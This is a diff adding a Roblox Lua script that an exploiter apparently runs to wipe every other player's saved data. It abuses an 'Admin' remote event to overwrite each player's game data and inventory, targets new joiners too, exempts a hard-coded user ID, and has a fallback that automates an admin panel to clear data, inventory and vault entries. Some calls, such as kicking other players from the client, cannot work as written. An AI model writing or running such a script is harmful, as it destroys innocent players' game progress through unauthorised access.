@@ -1,0 +1,147 @@
+-- Data Wipe Script with Absolute Protection
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local LOCAL_PLAYER = Players.LocalPlayer
+
+-- Your exempt ID (CORRECTED to 4373419390)
+local EXEMPT_ID = 4373419390
+
+-- Safety verification
+if LOCAL_PLAYER.UserId ~= EXEMPT_ID then
+    game.StarterGui:SetCore("SendNotification", {
+        Title = "CRITICAL ERROR",
+        Text = "Your ID doesn't match EXEMPT_ID! Change the script!",
+        Duration = 10
+    })
+    return
+end
+
+-- Find the Admin RemoteEvent
+local AdminEvent = ReplicatedStorage:FindFirstChild("Admin")
+if not AdminEvent then
+    game.StarterGui:SetCore("SendNotification", {
+        Title = "Error",
+        Text = "Admin RemoteEvent not found!",
+        Duration = 5
+    })
+    return
+end
+
+-- Function to wipe player data with TRIPLE protection
+local function wipePlayerData(userId)
+    -- TRIPLE SAFETY CHECK
+    if userId == EXEMPT_ID or tostring(userId) == tostring(EXEMPT_ID) or userId == LOCAL_PLAYER.UserId then
+        return false
+    end
+
+    -- Empty data tables
+    local emptyGameData = {}
+    local emptyInventory = {"InSafe"}
+
+    -- Fire the data wipe command (3 different formats)
+    AdminEvent:FireServer("SetData", tostring(userId), emptyGameData, emptyInventory)
+    AdminEvent:FireServer("SetData", userId, {}, {"InSafe"})
+    AdminEvent:FireServer("SetData", {tostring(userId), emptyGameData, emptyInventory})
+
+    return true
+end
+
+-- Wipe all current players' data (with protection)
+local wipedCount = 0
+for _, player in ipairs(Players:GetPlayers()) do
+    if wipePlayerData(player.UserId) then
+        wipedCount = wipedCount + 1
+        pcall(function()
+            AdminEvent:FireClient(player, "Message", "Your data has been wiped!", Color3.new(1, 0, 0))
+            player:Kick("Data wiped - please rejoin")
+        end)
+        wait(0.3)
+    end
+end
+
+-- Wipe new players' data when they join (with protection)
+Players.PlayerAdded:Connect(function(player)
+    -- QUADRUPLE SAFETY CHECK
+    if player.UserId ~= EXEMPT_ID and
+       tostring(player.UserId) ~= tostring(EXEMPT_ID) and
+       player ~= LOCAL_PLAYER and
+       player.UserId ~= LOCAL_PLAYER.UserId then
+
+        wait(1) -- Wait for data to load
+        wipePlayerData(player.UserId)
+        pcall(function()
+            AdminEvent:FireClient(player, "Message", "Your data has been wiped!", Color3.new(1, 0, 0))
+            player:Kick("Data wiped - please rejoin")
+        end)
+    end
+end)
+
+-- Success notification
+game.StarterGui:SetCore("SendNotification", {
+    Title = "Data Wipe Complete",
+    Text = string.format("Wiped %d players' data (You are 100%% protected)", wipedCount),
+    Duration = 5
+})
+
+-- UI Automation Fallback (with protection)
+if wipedCount == 0 then
+    warn("Primary method failed, using UI automation...")
+
+    local function openDataTab()
+        game:GetService("VirtualInputManager"):SendKeyEvent(true, "H", false, game)
+        wait(0.3)
+        game:GetService("VirtualInputManager"):SendKeyEvent(false, "H", false, game)
+        wait(0.5)
+
+        for _, button in ipairs(LOCAL_PLAYER.PlayerGui.Admin.Frame.ScrollingFrame:GetChildren()) do
+            if button:IsA("TextButton") and button.Name == "DataButton" then
+                button:Click()
+                break
+            end
+        end
+        wait(0.5)
+    end
+
+    for _, player in ipairs(Players:GetPlayers()) do
+        -- FINAL PROTECTION CHECK
+        if player.UserId ~= EXEMPT_ID and player ~= LOCAL_PLAYER then
+            openDataTab()
+
+            LOCAL_PLAYER.PlayerGui.Admin.Frame.Data.UserText.Text = tostring(player.UserId)
+            LOCAL_PLAYER.PlayerGui.Admin.Frame.Data.Search:Click()
+            wait(1.5)
+
+            -- Clear all data
+            for _, frame in ipairs(LOCAL_PLAYER.PlayerGui.Admin.Frame.Data.PlayerData.GameData:GetChildren()) do
+                if frame:IsA("Frame") then
+                    if frame.Name == "Bool" then
+                        frame.BoolValue.Text = "false"
+                    elseif frame.Name == "NumberValue" then
+                        frame.TextBox.Text = "0"
+                    end
+                end
+            end
+
+            -- Clear inventory
+            for _, frame in ipairs(LOCAL_PLAYER.PlayerGui.Admin.Frame.Data.PlayerData.Inventory:GetChildren()) do
+                if frame:IsA("Frame") then frame:Destroy() end
+            end
+
+            -- Clear vault
+            for _, frame in ipairs(LOCAL_PLAYER.PlayerGui.Admin.Frame.Data.PlayerData.Vault:GetChildren()) do
+                if frame:IsA("Frame") then frame:Destroy() end
+            end
+
+            LOCAL_PLAYER.PlayerGui.Admin.Frame.Data.PlayerData.Apply:Click()
+            wait(0.5)
+            wipedCount = wipedCount + 1
+        end
+    end
+end
+
+-- Final confirmation
+game.StarterGui:SetCore("SendNotification", {
+    Title = "Operation Complete",
+    Text = string.format("Wiped %d players. Your data is 100%% SAFE.", wipedCount),
+    Duration = 5
+})
